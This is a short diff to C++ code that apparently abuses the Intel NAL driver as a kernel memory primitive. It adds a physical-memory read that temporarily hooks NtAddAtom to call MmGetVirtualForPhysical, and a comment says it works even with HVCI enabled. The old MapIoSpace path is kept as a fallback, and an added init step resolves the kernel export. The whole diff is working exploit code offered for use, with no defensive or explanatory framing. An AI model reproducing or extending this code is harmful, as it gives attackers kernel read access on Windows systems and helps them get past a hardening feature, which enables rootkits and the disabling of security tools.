@@ -110,6 +110,26 @@ bool IntelNalPrimitive::unmap_io_space(std::uint64_t va, std::uint32_t sz) {
 bool IntelNalPrimitive::phys_read(std::uint64_t pa, void* out, std::size_t n) {
     if (!n || n > 0x200000) return false;
 
+    // Method 1: MmGetVirtualForPhysical → kread (works with HVCI)
+    if (mm_get_virt_) {
+        if (!hook_atom(mm_get_virt_)) goto fallback;
+
+        using Fn64 = std::uint64_t(NTAPI*)(PVOID, ULONG, PUSHORT);
+        auto fn = reinterpret_cast<Fn64>(
+            GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtAddAtom"));
+        if (!fn) { unhook_atom(); goto fallback; }
+
+        // RCX = physical address (PHYSICAL_ADDRESS is 64-bit on x64)
+        auto kva = fn(reinterpret_cast<PVOID>(static_cast<std::uintptr_t>(pa)), 0, nullptr);
+        unhook_atom();
+
+        if (kva >= 0xFFFF'0000'0000'0000ULL) {
+            return mem_copy(reinterpret_cast<std::uint64_t>(out), kva, n);
+        }
+    }
+
+fallback:
+    // Method 2: MapIoSpace (legacy, fails with HVCI on RAM pages)
     auto mapped = map_io_space(pa, static_cast<std::uint32_t>(n));
     if (!mapped) return false;
 
@@ -344,6 +364,12 @@ bool IntelNalPrimitive::init() {
     if (!alloc_pool_) {
         err_ = L"Cannot resolve ExAllocatePoolWithTag.";
         return false;
+    }
+
+    mm_get_virt_ = resolve_export("MmGetVirtualForPhysical");
+    if (mm_get_virt_) {
+        wprintf(L"[NAL]  MmGetVirtualForPhysical = 0x%llX\n",
+                (unsigned long long)mm_get_virt_);
     }
 
     return true;
